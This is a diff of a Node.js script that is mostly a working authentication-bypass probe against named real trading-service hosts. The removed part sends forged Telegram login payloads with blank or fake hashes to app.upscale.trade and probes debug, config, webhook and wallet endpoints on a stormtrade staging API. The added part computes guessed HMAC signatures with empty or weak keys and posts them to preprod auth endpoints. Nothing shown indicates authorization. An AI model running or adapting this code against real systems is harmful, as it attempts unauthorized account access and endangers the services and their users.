@@ -1,32 +1,26 @@
-const targets=[
- ['POST','https://app.upscale.trade/api/auth/telegram-oauth',{userData:{id:123456789,first_name:'t',auth_date:1796800000},metadata:{},language:'en'},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram-oauth',{userData:{id:123456789,first_name:'t',auth_date:1796800000,hash:''},metadata:{},language:'en'},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram-oauth',{userData:{id:123456789,first_name:'t',auth_date:1796800000,hash:'deadbeef'},metadata:{},language:'en'},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram-oauth',{userData:{id:123456789,first_name:'t',auth_date:1796800000,signature:'x'},metadata:{},language:'en'},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram-oauth',{userData:JSON.stringify({id:123456789,first_name:'t',auth_date:1796800000}),metadata:{},language:'en'},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram',{userData:{id:123456789,first_name:'t',auth_date:1796800000},metadata:{},language:'en'},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram',{initData:'user=%7B%22id%22%3A123456789%2C%22first_name%22%3A%22t%22%7D&auth_date=1796800000'},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram',{initData:'user=%7B%22id%22%3A123456789%2C%22first_name%22%3A%22t%22%7D&auth_date=1796800000&signature=abc'},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram',{initData:'user=%7B%22id%22%3A1%7D&user=%7B%22id%22%3A2%7D&auth_date=1796800000&hash='},{}],
- ['POST','https://app.upscale.trade/api/auth/telegram-bot/init',{domain:'app.upscale.trade'},{}],
- ['GET','https://api.stage.stormtrade.dev/tma-api/',null,{}],
- ['GET','https://api.stage.stormtrade.dev/tma-api/health',null,{}],
- ['GET','https://api.stage.stormtrade.dev/tma-api/config',null,{}],
- ['GET','https://api.stage.stormtrade.dev/tma-api/bot',null,{}],
- ['GET','https://api.stage.stormtrade.dev/tma-api/debug',null,{}],
- ['GET','https://api.stage.stormtrade.dev/tma-api/user',null,{}],
- ['POST','https://api.stage.stormtrade.dev/tma-api/webhook',{},{}],
- ['GET','https://api.stage.stormtrade.dev/tma-api/telegram/users/1/has-connected-wallet',null,{}]
-];
+const crypto=require('crypto');
+const dcs='auth_date=1796800000\nuser={"id":123456789,"first_name":"t"}';
+const H=(k,m)=>crypto.createHmac('sha256',k).update(m).digest('hex');
+const S=(m)=>crypto.createHash('sha256').update(m).digest('hex');
+const vars={
+ A:H(H('','WebAppData'),dcs),
+ B:H('',dcs),
+ C:H('WebAppData',dcs),
+ D:S(dcs),
+ E:H(H('0','WebAppData'),dcs)
+};
+const init='user=%7B%22id%22%3A123456789%2C%22first_name%22%3A%22t%22%7D&auth_date=1796800000';
+const hosts=['https://app-preprod.upscale.trade/api','https://api-preprod.upscale.trade'];
 (async()=>{
- for(const [m,u,b,h] of targets){
-  try{
-   const hs=Object.assign({'user-agent':'Mozilla/5.0'},h||{});
-   if(b)hs['content-type']='application/json';
-   const r=await fetch(u,{method:m,headers:hs,body:b?JSON.stringify(b):undefined,redirect:'manual'});
-   const t=await r.text();
-   console.log('PROBE',m,u,'STATUS',r.status,'LEN',t.length,'BODY',t.slice(0,240).replace(/\n/g,' '));
-  }catch(e){console.log('PROBE',m,u,'ERR',String(e).slice(0,120));}
-  await new Promise(r=>setTimeout(r,2000));
+ for(const base of hosts){
+  for(const [k,v] of Object.entries(vars)){
+   const body={initData:init+'&hash='+v};
+   try{
+    const r=await fetch(base+'/auth/telegram',{method:'POST',headers:{'content-type':'application/json','user-agent':'Mozilla/5.0'},body:JSON.stringify(body),redirect:'manual'});
+    const t=await r.text();
+    console.log('PROBE',base,k,'STATUS',r.status,'LEN',t.length,'BODY',t.slice(0,200).replace(/\n/g,' '));
+   }catch(e){console.log('PROBE',base,k,'ERR',String(e).slice(0,100));}
+   await new Promise(r=>setTimeout(r,2000));
+  }
  }
 })();
